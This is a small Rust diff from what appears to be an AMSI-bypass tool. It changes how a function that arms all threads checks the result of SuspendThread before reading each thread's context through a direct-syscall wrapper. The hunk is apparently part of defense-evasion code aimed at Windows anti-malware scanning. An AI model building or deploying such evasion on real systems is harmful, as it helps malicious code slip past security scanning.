@@ -353,7 +353,8 @@ unsafe fn arm_all_threads(amsi_addr: u64) {
                 // Suspend other threads before touching their context.
                 let mut did_suspend = false;
                 if !is_current {
-                    if let Ok(_prev) = SuspendThread(h) { did_suspend = true; }
+                    let prev = SuspendThread(h);
+                    if prev != 0xFFFFFFFF { did_suspend = true; }
                 }
 
                 let get_ret = nt_get_context_thread_syscall(handle, p);
